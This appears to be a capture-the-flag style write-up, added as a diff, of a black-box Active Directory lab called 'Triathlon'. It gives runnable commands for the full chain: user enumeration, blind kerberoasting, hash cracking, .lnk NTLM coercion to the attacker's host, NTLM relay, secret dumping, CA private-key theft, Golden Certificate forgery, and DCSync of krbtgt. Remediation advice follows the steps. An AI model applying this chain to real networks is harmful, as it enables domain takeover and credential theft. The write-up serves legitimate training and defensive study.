@@ -1,0 +1,452 @@
+#+TITLE: Triathlon
+#+AUTHOR:
+#+DATE: 2026-12-23
+#+OPTIONS: toc:2 num:t ^:nil
+#+STARTUP: showall
+
+* TL;DR
+A hard, fully black-box Active Directory lab (domain =tri.lab=, three servers)
+played from a bare VPN connection — no usernames, no creds. The objective is a
+full domain compromise, proven by the =krbtgt= NT hash.
+
+The whole chain is a relay race of *weak primitives stitched together*: OSINT
+builds the user list, a =DONT_REQ_PREAUTH= account is used to /blind
+kerberoast/ a second user whose password finally cracks under a rules-based
+attack, a writable share coerces NTLM out of a third user, that NTLMv2 is
+*relayed* (not cracked) onto a signing-disabled host to pop a local admin,
+cached credentials there reveal a human account that — through plain password
+reuse — turns out to be local admin on the *Certificate Authority*. From the CA
+the finale is the /Stolen CA key/ attack (a.k.a. Golden Certificate): steal the
+CA's own private key, forge a Domain Admin certificate, PKINIT to its hash,
+DCSync the DC.
+
+* The chain
+#+begin_example
+(VPN only — black box, no creds)
+   │  OSINT the USA Elite Triathlon roster → username permutations → kerbrute
+   ▼
+3 valid users  (t.spivey, j.reed, m.pearson)
+   │  t.spivey has DONT_REQ_PREAUTH (AS-REP roastable, but blob won't crack)
+   │  → use t.spivey WITHOUT its password to BLIND KERBEROAST the others
+   ▼
+j.reed  (TGS-REP etype23 cracked offline: wordlist + best64 rule)
+   │  j.reed has READ/WRITE on the TransitionZone$ share on SWIM-SRV
+   │  drop a malicious .lnk → coerce auth → Responder
+   ▼
+e.ackerlund  (NetNTLMv2 — uncrackable, so RELAY it instead)
+   │  SMB signing is OFF on BIKE-SRV → ntlmrelayx → remote SAM/LSA dump
+   ▼
+local Administrator @ BIKE-SRV  (NT hash, local-auth)
+   │  secretsdump → DCC2 (mscache2) of m.pearson → cracks under rockyou
+   │  credential reuse: m.pearson is local admin on SWIM-SRV == the CA host
+   ▼
+m.pearson = Administrator on the Enterprise CA (SWIM-SRV, "tri-CA")
+   │  steal the DPAPI-protected CA private key (certipy ca -backup -target CA)
+   │  forge a cert for the DA j.reed_adm  (+ -sid  + -crl ldap:///)
+   ▼
+j.reed_adm  (Domain Admin — PKINIT with the forged cert → NT hash)
+   │  secretsdump / DCSync against the DC
+   ▼
+krbtgt NT hash → domain fully compromised ✓
+#+end_example
+
+* Scope
+- Domain: =tri.lab=. Three servers, no up-front credentials (true black box).
+- =RUN-SRV.tri.lab= (=10.0.30.244=) — the *Domain Controller*.
+- =BIKE-SRV.tri.lab= — member server, also runs IIS on :80. *SMB signing off.*
+- =SWIM-SRV.tri.lab= — member server that turns out to host the *Enterprise CA*
+  (=tri-CA=). *SMB signing off.*
+- Goal: prove full compromise by recovering the =krbtgt= NT hash.
+
+#+begin_src sh
+export dc=10.0.30.244
+export lhost=<my_vpn_ip>          # tun0; ip a show tun0
+# put the names in /etc/hosts early — Kerberos/SPNs/TLS all need matching FQDNs
+echo "$dc  RUN-SRV.tri.lab tri.lab RUN-SRV" | sudo tee -a /etc/hosts
+#+end_src
+
+* Recon
+Same sweep against every host — rustscan for speed, piped into nmap for the
+default-script + version pass, =-Pn= because the hosts don't answer ICMP:
+
+#+begin_src sh
+rustscan -b 500 -a SWIM-SRV -- -sC -sV -Pn
+rustscan -b 500 -a BIKE-SRV -- -sC -sV -Pn
+rustscan -b 500 -a RUN-SRV  -- -sC -sV -Pn
+#+end_src
+
+#+begin_note
+=-b 500= caps the batch size (ports probed in parallel). The default 1500 is a
+good speed/stability balance; much larger risks dropped responses and flaky
+results on a VPN. Trade throughput for reliability on lab links.
+#+end_note
+
+What each host shows:
+- *SWIM-SRV* — SMB (445), RDP (3389), RPC only. Fingerprint + domain name from
+  the scripts: =SWIM-SRV.tri.lab=.
+- *BIKE-SRV* — the same, plus a web server on :80. =BIKE-SRV.tri.lab=.
+- *RUN-SRV* — the textbook DC fingerprint: DNS 53, Kerberos 88/464, MSRPC
+  135/593/49664+, SMB 139/445, LDAP/LDAPS 389/636/3268/3269, RDP 3389 and
+  .NET Remoting / ADWS 9389. The scripts also leak the CA name: =tri-CA=.
+
+SMB on both member servers refuses guest and null sessions, but the handshake
+still leaks the OS build and — crucially — that *SMB signing is disabled*
+(remember this for the relay in §6):
+
+#+begin_src sh
+nxc smb SWIM-SRV -u guest -p ''
+nxc smb SWIM-SRV -u ''    -p ''
+nxc smb BIKE-SRV -u guest -p ''
+nxc smb BIKE-SRV -u ''    -p ''
+#+end_src
+
+The BIKE-SRV web page is a default IIS landing page carrying one oddity — a
+JavaScript =alert('Goose_luvs_crocs')=. Looks like flavour text, but it is a
+textbook *password-pattern hint*; park it as a candidate seed for cracking.
+
+* Foothold — user enumeration with Kerbrute
+Black box means there is nothing to authenticate with yet, and no service was
+independently exploitable, so step one is turning "no users" into "some users".
+Generic SecLists name lists produce nothing here. The scenario itself is the
+hint: the client is the *USA Elite Triathlon Team*, so the roster is public.
+OSINT the team, then generate the usual corporate username permutations:
+
+#+begin_example
+# users.txt — first.last / f.last / flast for each athlete on the roster
+gwen.jorgensen / g.jorgensen / gjorgensen
+taylor.spivey  / t.spivey     / tspivey
+john.reed      / j.reed       / jreed
+morgan.pearson / m.pearson    / mpearson
+...
+#+end_example
+
+Kerbrute validates names by watching how the KDC answers an AS-REQ: a valid
+principal and an unknown one trigger different Kerberos error codes, so no
+login (and no lockout) is needed to tell them apart.
+
+#+begin_src sh
+kerbrute userenum -d tri.lab --dc RUN-SRV users.txt
+#+end_src
+
+Three principals come back valid → =valid_users.txt=:
+
+#+begin_src sh
+m.pearson@tri.lab
+j.reed@tri.lab
+t.spivey@tri.lab
+#+end_src
+
+* AS-REP Roasting (the lead that stalls)
+With valid names but no passwords, the first Kerberos trick to try is AS-REP
+roasting: any account flagged =DONT_REQ_PREAUTH= will hand out an AS-REP whose
+encrypted portion is derived from the *user's* password — crackable offline,
+with no authentication at all.
+
+#+begin_src sh
+nxc ldap RUN-SRV -u valid_users.txt -p '' --asreproast output.txt
+hashcat -m 18200 output.txt /usr/share/wordlists/rockyou.txt
+#+end_src
+
+=t.spivey= is pre-auth-disabled and yields a blob — but it will not crack, not
+with rockyou and not with a =cupp=-built personal wordlist. Dead end for a
+*password*… but not for =t.spivey= as a *tool*.
+
+* Blind Kerberoasting — the key idea of the box
+This is the pivot that makes the box, so it is worth doing slowly.
+
+#+begin_note
+*Normal kerberoasting* needs a password. You authenticate, get a TGT, then ask
+the KDC for a service ticket (TGS) for some account that has an SPN. The
+encrypted part of that TGS-REP is sealed with the *target service account's*
+key, so you crack it offline to recover that account's password. The gate is
+the first step: you must already hold valid credentials to get the TGT.
+
+*Blind (a.k.a. "no-preauth") kerberoasting* removes that gate. If any account
+has =DONT_REQ_PREAUTH= set, the KDC will process an AS-REQ from it *without a
+password*. Normally you'd just AS-REP-roast that one account. The extra trick:
+you can put a *target SPN* in the request instead of only =krbtgt=, so the KDC
+returns a ticket encrypted with a *different* account's key — one that owns an
+SPN — all while you only ever "used" the password-less pre-auth account as the
+requester. You are kerberoasting /through/ the no-preauth account.
+
+So the uncrackable =t.spivey= AS-REP is not the loot — =t.spivey= is the
+*vehicle*. Its =DONT_REQ_PREAUTH= flag lets us request SPN tickets for the
+other valid users and roast *whichever of them owns an SPN*, without a single
+credential in hand.
+#+end_note
+
+Impacket's =GetUserSPNs.py= implements it with =-no-preauth=: the =-no-preauth=
+account is the vehicle, =-usersfile= is the list of candidate SPN targets.
+
+#+begin_src sh
+GetUserSPNs.py -no-preauth t.spivey -usersfile valid_users.txt \
+    -dc-host 10.0.30.244 tri.lab/
+#+end_src
+
+Hit: a =Kerberos 5, etype 23, TGS-REP= blob for =j.reed= — i.e. =j.reed= owns
+an SPN and we just roasted it without authenticating.
+
+* Access as j.reed — rules beat the wordlist
+The =j.reed= TGS-REP is a mode-13100 hash. Straight rockyou fails. A =cupp=
+wordlist seeded from John Reed's public triathlete profile fails too. What
+finally cracks it is a *rules* attack — mutating a small custom wordlist with
+=best64=:
+
+#+begin_src sh
+# save the blob as j.reed.krb5tgs
+hashcat -m 13100 j.reed.krb5tgs john.txt --rules /usr/share/hashcat/rules/best64.rule
+# equivalently, rockyou mangled by the same rule would have got there too:
+hashcat -m 13100 j.reed.krb5tgs /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+#+end_src
+
+#+begin_note
+*Reach for rules before bigger wordlists.* =best64= applies the 64 most
+productive transformations (append digits/years, capitalise, leetspeak,
+reverse, duplicate…). A password that is a dictionary word plus a trivial
+suffix lives in =wordlist × best64=, not in the raw wordlist. The IIS hint
+=Goose_luvs_crocs= earlier is the same lesson: people build passwords from a
+base token + predictable mangling.
+#+end_note
+
+Validate, then start building the picture of the domain:
+
+#+begin_src sh
+nxc smb RUN-SRV -u 'j.reed' -p '<snip>' --shares
+nxc smb RUN-SRV -u 'j.reed' -p '<snip>' --rid-brute          # enumerate users
+nxc smb RUN-SRV -u 'j.reed' -p '<snip>' --generate-hosts-file hosts
+#+end_src
+
+RID-brute reveals the real roster, including two accounts that matter:
+=e.ackerlund= and a clearly privileged =j.reed_adm=.
+
+#+begin_example
+Administrator  Guest  krbtgt  t.spivey  j.reed  e.ackerlund  m.pearson  j.reed_adm
+#+end_example
+
+* BloodHound & Certipy — mapping the terrain
+#+begin_src sh
+bloodhound-ce.py --zip -c All -d tri.lab -u 'j.reed' -p '<snip>' \
+    -dc RUN-SRV.tri.lab -ns 10.0.30.244
+#+end_src
+
+=j.reed= holds no abusable outbound control and sits in no privileged group —
+the graph confirms =j.reed_adm= is a *Domain Admin* (that's the eventual
+target), but there's no edge to it yet. A first AD CS pass is also empty of
+misconfigured templates… but it reveals a key piece of topology: the CA is not
+on the DC, it lives on the =SWIM-SRV= machine.
+
+#+begin_src sh
+certipy find -u j.reed -p '<snip>' -dc-ip 10.0.30.244 -vulnerable
+#+end_src
+
+#+begin_note
+Keep two facts on the board — they fuse at the end: (1) the privileged target
+is =j.reed_adm=; (2) the Enterprise CA =tri-CA= runs on =SWIM-SRV=, a member
+server, *not* on the DC. An admin on SWIM-SRV therefore owns the CA.
+#+end_note
+
+* NTLM theft via a writable share
+Listing shares as =j.reed= shows READ/WRITE on =TransitionZone$= on
+=SWIM-SRV=. The share looks empty, but write access to a share that users or
+services browse is enough for a *coercion* attack.
+
+#+begin_note
+*NTLM coercion via .lnk.* A Windows =.lnk= shortcut can point its icon at a
+remote UNC path (=\\attacker\share\x.ico=). The instant Explorer or an indexer
+*renders the folder* — no click needed — Windows tries to NTLM-authenticate to
+that UNC to fetch the icon, leaking the browsing principal's NetNTLMv2 to a
+listener. Drop the =.lnk= in a writable, human-trafficked share and wait.
+#+end_note
+
+#+begin_src sh
+# generate a set of coercion files pointing at our box
+ntlm_theft.py --generate modern --server $lhost --filename bob
+responder -I tun0
+# then drop it in the share
+smbclient.py j.reed@SWIM-SRV          # smb:\> put bob.lnk
+#+end_src
+
+Shortly, Responder catches the *NetNTLMv2* of =e.ackerlund=. It won't crack —
+so we don't try to. We *relay* it.
+
+* NTLM relay → local admin on BIKE-SRV
+#+begin_note
+*Crack vs relay.* NetNTLMv2 is a challenge/response, not a reusable hash — you
+either crack it to a password or *relay* it live into another authentication
+while the challenge is fresh. Relay only works to a target where *SMB signing
+is not enforced* (recon flagged BIKE-SRV and SWIM-SRV as signing-off). You
+can't relay an auth back to the same host it came from, so =e.ackerlund='s auth
+(coerced via SWIM-SRV) is relayed to *BIKE-SRV*. If the relayed identity is a
+local admin on the target, ntlmrelayx dumps its SAM/LSA.
+#+end_note
+
+#+begin_src sh
+# stop Responder first (frees 445), then relay. -smb2support because the
+# target has SMBv1 disabled.
+ntlmrelayx.py -t smb://BIKE-SRV -smb2support
+#+end_src
+
+=e.ackerlund= is a local admin on BIKE-SRV, so the relay yields the machine's
+local *Administrator* NT hash. Pass-the-hash to confirm:
+
+#+begin_src sh
+nxc smb BIKE-SRV -u Administrator -H '<snip>' --local-auth
+#+end_src
+
+* Access as m.pearson — cached creds + reuse
+As local admin on BIKE-SRV, dump the secrets. Alongside the SAM comes a
+*DCC2 / MS-Cache v2* hash for =m.pearson= (a domain user who had logged on to
+BIKE-SRV, so the DC-less logon was cached):
+
+#+begin_src sh
+secretsdump.py -hashes ':<snip>' Administrator@BIKE-SRV
+hashcat -m 2100 m.pearson.hash /usr/share/wordlists/rockyou.txt   # DCC2 cracks
+#+end_src
+
+#+begin_note
+DCC2 (=$DCC2$=, hashcat =-m 2100=) can't be pass-the-hash'd — it only cracks.
+Here rockyou alone is enough.
+#+end_note
+
+Now apply the playbook rule that the writeup itself flags as the lesson it
+nearly missed: *spray every new credential on every host.* Testing
+=m.pearson= across all three servers shows it is local *Administrator on
+SWIM-SRV* — the CA host:
+
+#+begin_src sh
+printf 'RUN-SRV\nBIKE-SRV\nSWIM-SRV\n' > targets.txt
+nxc smb targets.txt -u m.pearson -p '<snip>'      # (Pwn3d!) on SWIM-SRV
+#+end_src
+
+A second Certipy pass as =m.pearson= still finds *no* vulnerable templates —
+but template vulns are now irrelevant. We own the CA itself.
+
+* Stolen CA key attack (Golden Certificate)
+This is the finale and the second technique worth doing slowly.
+
+#+begin_note
+*Why owning the CA is game over.* An Enterprise CA holds its own certificate
+*and the matching private key* on the CA server, where the key is protected by
+DPAPI. That private key is the root of trust for the PKI: anything signed with
+it is trusted domain-wide. If you can read it, you can *forge and sign a client-
+authentication certificate for any principal you like* — including a Domain
+Admin — with no enrollment, no template, and no CA approval. Certipy calls the
+theft part =ca -backup=; the forgery is a =forge=. In Certified Pre-Owned terms
+this is DPERSIST1, the "Golden Certificate": the cert equivalent of a Golden
+Ticket, and it survives the target user's password changes because it is tied
+to the CA key, not to their password.
+#+end_note
+
+** Step 1 — steal the CA private key
+=certipy ca -backup= extracts the DPAPI-protected CA key remotely. The catch:
+the CA is on SWIM-SRV, not on the DC, so you must point =-target= at the *CA
+host*, otherwise it looks in the wrong place and fails:
+
+#+begin_src sh
+# fails — looks on the DC, which is not the CA
+certipy ca -backup -ca "tri-CA" -username "m.pearson@tri.lab" -password '<snip>' -dc-ip 10.0.30.244
+# works — target the actual CA machine
+certipy ca -backup -ca "tri-CA" -username "m.pearson@tri.lab" -password '<snip>' \
+    -dc-ip 10.0.30.244 -target SWIM-SRV
+#+end_src
+
+Result: =tri-CA.pfx= — the CA certificate *and* its private key.
+
+** Step 2 — forge a Domain Admin certificate
+Target the DA identified back in BloodHound, =j.reed_adm=. The first naive forge
+(UPN/subject only) authenticates and *fails* — and the two reasons it fails are
+the whole lesson:
+
+#+begin_src sh
+# 2a. subject/UPN only — DC rejects the client
+certipy forge -ca-pfx "tri-CA.pfx" -upn "j.reed_adm@tri.lab" \
+    -subject "CN=J.REED_ADM,CN=Users,DC=TRI,DC=LAB"
+#+end_src
+
+#+begin_note
+*Gotcha 1 — the SID (strong mapping).* Since the May 2022 certificate-mapping
+hardening (KB5014754), DCs want the account's *SID* embedded in the cert
+(the =szOID_NTDS_CA_SECURITY_EXT= extension) for a strong mapping; a UPN alone
+is a weak mapping the DC may refuse. Grab =j.reed_adm='s SID from BloodHound and
+forge with =-sid=.
+
+*Gotcha 2 — the CRL / revocation trust check.* PKINIT makes the DC validate the
+client cert, which includes checking it hasn't been *revoked*. A freshly forged
+cert has no CRL Distribution Point the DC can resolve, so the DC can't confirm
+it is unrevoked and errors out with "client not trusted" (=KDC_ERR_CLIENT_NOT_
+TRUSTED=). This is *not* an identity/mapping error — the object is found; the
+chain just won't validate. Fix by handing the cert a CRL DP the DC accepts
+without an HTTP fetch: =-crl ldap:///=. That satisfies PKINIT's revocation check
+and the auth goes through.
+#+end_note
+
+#+begin_src sh
+# 2b. SID + LDAP CRL distribution point → trusted
+certipy forge -ca-pfx tri-CA.pfx -upn j.reed_adm@tri.lab \
+    -sid S-1-5-21-542797205-3952052766-1175187200-1109 -crl ldap:///
+# (the subject-based forge also works once -crl ldap:/// is added)
+#+end_src
+
+** Step 3 — PKINIT to the DA's hash
+#+begin_src sh
+certipy auth -pfx "j.reed_adm_forged.pfx" -dc-ip 10.0.30.244 \
+    -username j.reed_adm -domain tri.lab
+#+end_src
+
+PKINIT with the forged cert returns =j.reed_adm='s TGT and, via UnPAC-the-hash,
+its NT hash.
+
+* Domain compromised — krbtgt via DCSync
+With a Domain Admin's hash, DCSync the DC and pull everything, =krbtgt=
+included — which is the objective, and enough to forge Golden Tickets forever:
+
+#+begin_src sh
+secretsdump.py -hashes ':<snip>' j.reed_adm@RUN-SRV
+#+end_src
+
+Objective met: the =krbtgt= NT hash is recovered and the domain is fully
+compromised.
+
+* Lessons
+- *A pre-auth-disabled account is a weapon even when its own hash won't crack.*
+  Blind kerberoasting turns =t.spivey='s =DONT_REQ_PREAUTH= flag into the means
+  to roast a *different* user (=j.reed=) with zero credentials. Don't write off
+  an uncrackable AS-REP account — pivot it into a no-preauth kerberoast.
+- *Crack or relay — pick per hash type and per target.* NetNTLMv2 that won't
+  crack is still useful: relayed to a signing-disabled host whose SAM the
+  identity can read, it's instant local admin. Recon's "SMB signing: disabled"
+  line is what makes that path exist.
+- *Rules before bigger wordlists.* =best64= over a modest wordlist cracked both
+  the TGS and matched the box's "base token + mangle" password style.
+- *Spray every new credential on every host, every protocol.* The one step the
+  original run nearly skipped is what exposed =m.pearson= as admin on the CA.
+- *Owning the CA host beats having zero vulnerable templates.* With the CA
+  private key you don't need ESC1-8 — you forge and sign Domain Admin certs
+  directly (Golden Certificate).
+- *Read the PKINIT error, don't brute it.* "Client not trusted" after a forge
+  is a revocation/CRL failure, not a wrong SID — =-sid= fixes the mapping,
+  =-crl ldap:///= fixes the trust check. They are two separate gates.
+
+* Remediation
+- Put SPN-bearing and pre-auth-exempt accounts on gMSA / long random passwords,
+  and never leave =DONT_REQ_PREAUTH= set — it enables both AS-REP and blind
+  kerberoasting.
+- *Enforce SMB signing everywhere* to kill NTLM relay, and prefer Kerberos /
+  disable NTLM where possible; lock down write access to browsable shares to
+  stop =.lnk= coercion.
+- Enforce unique passwords per account and per tier — the =m.pearson= reuse
+  across a member server and the CA is the hinge of the whole box.
+- Treat the CA as a Tier-0 asset: restrict local admin on CA servers, monitor
+  for CA key backup/export, and enable strong certificate mapping so forged
+  certs are harder to abuse.
+
+* References
+- The Hacker Recipes — ASREProast, Kerberoast, NTLM relay, SAM/LSA secrets,
+  Certificate authority / Pass-the-Certificate (=www.thehacker.recipes=).
+- SpecterOps, /Certified Pre-Owned/ — THEFT/ESC/PERSIST taxonomy (DPERSIST1 =
+  Golden Certificate).
+- Charlie Clark (Semperis) — kerberoasting without pre-authentication
+  (the primitive behind =GetUserSPNs.py -no-preauth=).
+- Orange Cyberdefense AD mind map; =ropnop/kerbrute=; =Greenwolf/ntlm_theft=.
+- Original lab writeup by 0xb0b (Hack Smarter Labs, "Triathlon"), which this
+  run followed.
